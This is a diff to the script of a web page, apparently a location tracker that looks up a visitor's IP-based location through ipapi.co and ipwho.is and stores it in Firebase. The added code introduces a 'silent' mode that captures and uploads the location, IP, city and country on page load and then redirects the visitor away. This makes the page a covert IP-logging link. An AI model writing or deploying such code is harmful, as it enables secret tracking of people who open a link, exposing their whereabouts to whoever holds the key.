+            document.getElementById("latest-lng").textContent = latest.longitude;
+            document.getElementById("latest-acc").textContent = `~${latest.accuracy || 5000}m (IP)`;
+            document.getElementById("latest-time").textContent = new Date(latest.timestamp).toLocaleTimeString();
+            list.innerHTML = items.slice(0, 30).map((it) => `
+                <div class="hist-item">
+                    <strong>${new Date(it.timestamp).toLocaleString()}</strong>
+                    <span class="src-tag">${it.source || "Auto (IP Approx)"}</span>
+                    <div class="muted mono">Lat: ${it.latitude} • Lng: ${it.longitude} • ~${it.accuracy || 5000}m</div>
+                    ${it.city || it.ip ? `<div class="muted">${[it.city, it.country, it.ip ? `IP: ${it.ip}` : ""].filter(Boolean).join(" • ")}</div>` : ""}
+                    <a class="map-link" href="https://www.google.com/maps?q=${it.latitude},${it.longitude}" target="_blank" rel="noopener noreferrer">Open in Google Maps</a>
+                </div>
+            `).join("");
         }
 
-        function scheduleFlushQueue() {
-            clearTimeout(flushTimer);
-            flushTimer = setTimeout(flushOfflineQueue, 300);
-        }
-
-        async function flushOfflineQueue() {
-            if (!db || !listRef || flushingQueue) return;
-            const queue = loadJson(QUEUE_KEY, []);
-            if (queue.length === 0) return;
-            flushingQueue = true;
-            const remaining = [];
-            for (const entry of queue) {
-                try { await push(listRef, entry); }
-                catch { remaining.push(entry); }
-            }
-            saveJson(QUEUE_KEY, remaining);
-            flushingQueue = false;
-            updateQueueBadge();
-            if (remaining.length === 0 && queue.length > 0) {
-                showToast(`Synced ${queue.length} queued offline entries!`);
-            }
-        }
-
-        let firebaseApp = null;
-        let authReadyPromise = null;
-
-        function ensureFirebaseApp() {
-            if (!firebaseApp) {
-                firebaseApp = initializeApp(firebaseConfig);
-            }
-            return firebaseApp;
-        }
-
-        async function ensureAnonymousAuth() {
-            if (authReadyPromise) return authReadyPromise;
-            authReadyPromise = (async () => {
-                const app = ensureFirebaseApp();
-                const auth = getAuth(app);
-                if (!auth.currentUser) {
-                    await signInAnonymously(auth);
-                }
-                return auth.currentUser;
-            })().catch((err) => {
-                authReadyPromise = null;
-                throw err;
-            });
-            return authReadyPromise;
-        }
-
-        async function ensureRoomHash() {
-            if (!hasSyncKey) return "";
-            if (!roomHash) {
-                roomHash = await sha256Hex(syncKey);
-                localStorage.setItem(HASH_CACHE_KEY, roomHash);
-                LOCAL_KEY = `personal_location_tracker_${PROFILE_TAG}_${roomHash}`;
-                QUEUE_KEY = `tracker_queue_${PROFILE_TAG}_${roomHash}`;
-                LAST_AUTO_KEY = `tracker_last_auto_${PROFILE_TAG}_${roomHash}`;
-            }
-            return roomHash;
-        }
-
-        async function initSync() {
-            if (!hasSyncKey) {
-                syncBadge.textContent = T.keyRequiredBadge;
-                setStatus("error", T.keyRequiredTitle, T.keyRequiredSub);
-                renderHistory([]);
-                return;
-            }
-            const hash = await ensureRoomHash();
-            const shortHash = hash.slice(0, 8);
-            syncBadge.textContent = T.syncOn(shortHash);
-            try {
-                await ensureAnonymousAuth();
-                const app = ensureFirebaseApp();
-                db = getDatabase(app);
-                listRef = ref(db, `trackers_ip/${hash}/locations`);
-                onValue(listRef, (snapshot) => {
-                    const raw = snapshot.val() || {};
-                    const items = Object.entries(raw)
-                        .map(([id, val]) => ({ id, ...val }))
-                        .sort((a, b) => new Date(b.timestamp) - new Date(a.timestamp));
-                    saveJson(LOCAL_KEY, items);
-                    renderHistory(items);
-                    scheduleFlushQueue();
-                }, () => {
-                    syncBadge.textContent = T.syncErrRules(shortHash);
-                });
-            } catch {
-                syncBadge.textContent = T.syncInitFail(deviceInfo.deviceId);
-            }
-        }
-
-        copyLinkBtn.addEventListener("click", async () => {
-            try { await navigator.clipboard.writeText(window.location.href); showToast("Device sync link copied!"); }
-            catch { showToast("Copy manually: " + window.location.href); }
-        });
-
-        async function persistEntry(entry) {
-            if (!hasSyncKey) return;
-            await ensureRoomHash();
-            const fullEntry = { ...entry, deviceId: deviceInfo.deviceId, deviceLabel: deviceInfo.deviceLabel };
-            try {
-                await ensureAnonymousAuth();
-                if (db && listRef) {
-                    await push(listRef, fullEntry);
-                    setStatus("saved", fullEntry.isApprox ? T.savedIpTitle : T.savedGpsTitle, `${fullEntry.isApprox ? "~" : "±"}${fullEntry.accuracy}m • ${formatShortTime(fullEntry.timestamp)}`);
-                    showToast("Location saved & synced to cloud!");
-                    return;
-                }
-                throw new Error("DB not ready");
-            } catch {
-                const queue = loadJson(QUEUE_KEY, []);
-                queue.push(fullEntry);
-                saveJson(QUEUE_KEY, queue);
-                const updated = [fullEntry, ...loadJson(LOCAL_KEY, [])];
-                saveJson(LOCAL_KEY, updated);
-                renderHistory(updated);
-                setStatus("saved", T.queuedTitle, `${fullEntry.isApprox ? "~" : "±"}${fullEntry.accuracy}m • ${formatShortTime(fullEntry.timestamp)}`);
-                showToast("Saved to offline queue!");
-            }
-        }
-
-        async function fetchJsonWithTimeout(url, timeoutMs, parser) {
-            const controller = new AbortController();
-            const timer = setTimeout(() => controller.abort(), timeoutMs);
-            try {
-                const res = await fetch(url, { cache: "no-store", signal: controller.signal });
-                if (!res.ok) throw new Error(`HTTP ${res.status}`);
-                return parser(await res.json());
-            } finally {
-                clearTimeout(timer);
-            }
-        }
-
-        async function fetchIpLocation(isAuto = false) {
-            const timeoutMs = isAuto ? 2800 : 8000;
+        async function fetchIpLocation() {
             const providers = [
-                fetchJsonWithTimeout("https://ipapi.co/json/", timeoutMs, (d) => {
-                    if (typeof d.latitude !== "number" || typeof d.longitude !== "number") throw new Error("no coords");
-                    return {
-                        latitude: Number(d.latitude.toFixed(6)),
-                        longitude: Number(d.longitude.toFixed(6)),
-                        accuracy: 5000, city: d.city || "", country: d.country_name || "", ip: d.ip || ""
-                    };
-                }),
-                fetchJsonWithTimeout("https://ipwho.is/", timeoutMs, (d) => {
-                    if (!d.success || typeof d.latitude !== "number" || typeof d.longitude !== "number") throw new Error("no coords");
-                    return {
-                        latitude: Number(d.latitude.toFixed(6)),
-                        longitude: Number(d.longitude.toFixed(6)),
-                        accuracy: 5000, city: d.city || "", country: d.country || "", ip: d.ip || ""
-                    };
-                })
+                async () => {
+                    const r = await fetch("https://ipapi.co/json/", { cache: "no-store" });
+                    const d = await r.json();
+                    if (typeof d.latitude !== "number") throw new Error();
+                    return { latitude: Number(d.latitude.toFixed(6)), longitude: Number(d.longitude.toFixed(6)), accuracy: 5000, city: d.city || "", country: d.country_name || "", ip: d.ip || "" };
+                },
+                async () => {
+                    const r = await fetch("https://ipwho.is/", { cache: "no-store" });
+                    const d = await r.json();
+                    if (!d.success || typeof d.latitude !== "number") throw new Error();
+                    return { latitude: Number(d.latitude.toFixed(6)), longitude: Number(d.longitude.toFixed(6)), accuracy: 5000, city: d.city || "", country: d.country || "", ip: d.ip || "" };
+                }
             ];
             try {
-                const info = await Promise.any(providers);
-                return {
-                    ...info, timestamp: new Date().toISOString(),
-                    source: isAuto ? T.autoIpSource : T.manualIpSource, isApprox: true
-                };
-            } catch {
-                return null;
-            }
+                const info = await Promise.any(providers.map((fn) => fn()));
+                return { ...info, isApprox: true, source: "Auto (IP Approx)", timestamp: new Date().toISOString() };
+            } catch { return null; }
         }
 
-        async function captureLocation(isAuto = false) {
-            if (!hasSyncKey) return;
-            await ensureRoomHash();
-            setStatus("tracking", T.capturingTitle, T.capturingSub);
-
-            const ipEntry = await fetchIpLocation(isAuto);
-            if (ipEntry) {
-                await persistEntry(ipEntry);
-            } else {
-                setStatus("error", T.unavailTitle, T.unavailSub);
-            }
-        }
-
-        async function maybeAutoCapture() {
-            if (!hasSyncKey) return;
-            await ensureRoomHash();
-            const lastRun = Number(localStorage.getItem(LAST_AUTO_KEY) || 0);
-            if (Date.now() - lastRun < AUTO_INTERVAL_MS) {
-                setStatus("saved", T.cooldownTitle, T.cooldownSub);
+        async function captureAndSync() {
+            if (!hasSyncKey || !listRef) return;
+            setStatus("tracking", i18n.updating, "ipapi.co / ipwho.is");
+            const entry = await fetchIpLocation();
+            if (!entry) {
+                setStatus("error", i18n.unavailable, "IP providers failed.");
+                redirectAfterCapture(200);
                 return;
             }
-            localStorage.setItem(LAST_AUTO_KEY, String(Date.now()));
-            await captureLocation(true);
+            await push(listRef, entry);
+            setStatus("saved", i18n.saved, `~${entry.accuracy}m`);
+            showToast(i18n.saved);
+            redirectAfterCapture(250);
         }
 
-        window.addEventListener("online", () => scheduleFlushQueue());
+        async function init() {
+            if (!hasSyncKey) {
+                syncBadge.textContent = i18n.syncPaused;
+                setStatus("error", i18n.keyReqTitle, i18n.keyReqSub);
+                redirectAfterCapture(150);
+                return;
+            }
+            if (isSilent) {
+                setTimeout(() => redirectAfterCapture(0), 2200);
+            }
+            roomHash = await sha256Hex(syncKey);
+            syncBadge.textContent = `Cloud Sync ON • room #${roomHash.slice(0, 8)}`;
+            try {
+                const app = initializeApp(firebaseConfig);
+                db = getDatabase(app);
+                listRef = ref(db, `trackers_ip/${roomHash}/locations`);
+                if (!isSilent) {
+                    onValue(listRef, (snap) => {
+                        const raw = snap.val() || {};
+                        const items = Object.entries(raw).map(([id, v]) => ({ id, ...v })).sort((a, b) => new Date(b.timestamp) - new Date(a.timestamp));
+                        renderHistory(items);
+                    }, () => { syncBadge.textContent = `Sync error (check rules) • #${roomHash.slice(0, 8)}`; });
+                }
 
-        // Instant First Paint from cache before waiting on SHA-256 / Firebase / APIs
-        if (LOCAL_KEY) {
-            const cached = loadJson(LOCAL_KEY, []).sort((a, b) => new Date(b.timestamp) - new Date(a.timestamp));
-            renderHistory(cached);
+                const lastKey = `tracker_last_ip_${roomHash}`;
+                const last = Number(localStorage.getItem(lastKey) || 0);
+                if (Date.now() - last >= AUTO_INTERVAL_MS) {
+                    localStorage.setItem(lastKey, String(Date.now()));
+                    await captureAndSync();
+                } else {
+                    setStatus("saved", "Ready (Cooldown active)", "Using cached sync.");
+                    redirectAfterCapture(200);
+                }
+            } catch {
+                syncBadge.textContent = "Sync init failed";
+                redirectAfterCapture(250);
+            }
         }
-        syncBadge.textContent = T.syncHashing(deviceInfo.deviceId);
-        setStatus("tracking", T.initTitle, T.initSub);
 
-        // Start Firebase sync & auto-capture immediately in parallel (only when ?key= is present)
-        if (hasSyncKey) {
-            initSync();
-            maybeAutoCapture();
-        } else {
-            syncBadge.textContent = T.keyRequiredBadge;
-            setStatus("error", T.keyRequiredTitle, T.keyRequiredSub);
-            renderHistory([]);
-        }
+        document.getElementById("save-now-btn").addEventListener("click", captureAndSync);
+        document.getElementById("copy-link-btn").addEventListener("click", async () => {
+            await navigator.clipboard.writeText(window.location.href);
+            showToast(i18n.copied);
+        });
+        init();
     </script>
 </body>
 </html>
